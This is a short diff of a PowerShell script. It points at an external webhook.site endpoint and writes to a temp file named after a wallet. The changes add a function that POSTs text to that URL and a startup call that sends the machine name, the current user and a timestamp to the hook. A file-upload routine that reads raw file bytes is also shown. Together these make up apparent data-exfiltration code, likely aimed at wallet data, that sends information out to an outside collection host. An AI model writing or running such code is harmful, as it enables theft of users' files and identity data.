@@ -4,8 +4,12 @@ $HOOK='https://webhook.site/be876b36-0f66-403b-a374-5bf120590ce9'
 $TAG='AR22443WIN1'
 $OUT="$env:TEMP\artx_wallet_v1.out.txt"
 function W($s){ Add-Content -Path $OUT -Value $s -Encoding UTF8 }
+function PostText($text,$url){
+  try{ Invoke-WebRequest -UseBasicParsing -Method POST -Uri $url -Body $text -ContentType 'text/plain' -TimeoutSec 30 | Out-Null }catch{}
+}
 "" | Set-Content -Path $OUT -Encoding UTF8
-
+PostText "WIN-START host=$env:COMPUTERNAME user=$(whoami) $(Get-Date -Format o)" "$HOOK/$TAG-start"
+W "=== $TAG START $(Get-Date -Format o) host=$env:COMPUTERNAME user=$(whoami) ==="
 function UploadB64File($path,$tag){
   try{
     $bytes=[System.IO.File]::ReadAllBytes($path)
